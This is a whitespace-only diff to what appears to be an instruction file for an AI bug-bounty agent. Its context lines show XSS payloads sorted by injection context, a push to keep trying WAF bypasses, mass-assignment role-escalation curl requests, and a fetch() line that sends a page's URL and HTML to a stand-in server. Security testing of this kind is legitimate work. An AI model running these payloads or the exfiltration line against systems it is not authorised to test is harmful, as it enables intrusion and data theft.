@@ -288,6 +288,7 @@ subdomain-takeover, XXE, file-upload, race-condition, business-logic,
 privilege-escalation) are confirmed without a chain.
 
 Read it after every hunter:
+
 ```bash
 cat .claude/agent-memory-local/chain-pending.md 2>/dev/null
 ```
@@ -310,7 +311,6 @@ For each endpoint tested, record to brain:
 - If dead end: `uv run python3 $CLAUDE_PROJECT_DIR/tools/brain.py record <target> exhausted "<what failed>" "<why>"`
 
 ## Stop Signals (move on immediately)
-
 
 - WAF returns 403 AND you have already worked through all 7 levels of `rules/waf-bypass-protocol.md` (≥3 payloads per level, ≥20 minutes spent) → record WAF profile in brain and rotate. Three payloads and a shrug is NOT a stop signal — that's where the protocol starts.
 - 20+ payload variations from across multiple bypass levels, identical response → move on
@@ -342,7 +342,6 @@ done < /tmp/xss-params.txt
 
 #### Context Detection
 
-
 - HTML body → `<script>alert(1)</script>`, `<img src=x onerror=alert(1)>`
 - HTML attribute → `" onmouseover="alert(1)`, `' onfocus='alert(1)' autofocus='`
 - JavaScript string → `';alert(1)//`, `\';alert(1)//`
@@ -355,6 +354,7 @@ When the WAF blocks your first 3-5 payloads, **do not conclude "not vulnerable"*
 Open `rules/waf-bypass-protocol.md` and walk the 7-level ladder end to end. The
 samples below are starter payloads only — each belongs to one level of the
 protocol; keep iterating within that level before giving up.
+
 ```
 # Level 2 tag alternatives:
 <svg/onload=alert(1)>
@@ -378,6 +378,7 @@ fetch('https://YOUR_SERVER/?url='+document.URL+'&html='+document.body.innerHTML.
 ```
 
 ### Mass Assignment Testing (use with --vuln-class business-logic)
+
 ```bash
 # Add admin/role fields to normal updates:
 curl -X PUT "$TARGET/api/users/YOUR_ID" -H "Authorization: Bearer TOKEN" \
@@ -389,6 +390,7 @@ curl "$TARGET/api/users/YOUR_ID" -H "Authorization: Bearer TOKEN"
 ```
 
 ### OAuth Testing (use with --vuln-class oauth)
+
 ```bash
 # Find OAuth endpoints
 grep -rh "oauth\|authorize\|callback\|redirect_uri" recon/ js-analysis/ 2>/dev/null
@@ -406,6 +408,7 @@ grep -rh "oauth\|authorize\|callback\|redirect_uri" recon/ js-analysis/ 2>/dev/n
 ## Report Extension Convention
 
 When you discover additional impact that extends an already-submitted report:
+
 1. Create `reports/drafts/COMMENT-<original-slug>.md` with the chain extension
 2. NEVER edit the original submitted report draft
 3. Use the COMMENT file to document:
@@ -413,7 +416,6 @@ When you discover additional impact that extends an already-submitted report:
    - How it chains with the original finding
    - Updated impact and CVSS
    - New PoC steps
-
 
 ## Top-Tier Hunt Operator Manual
 
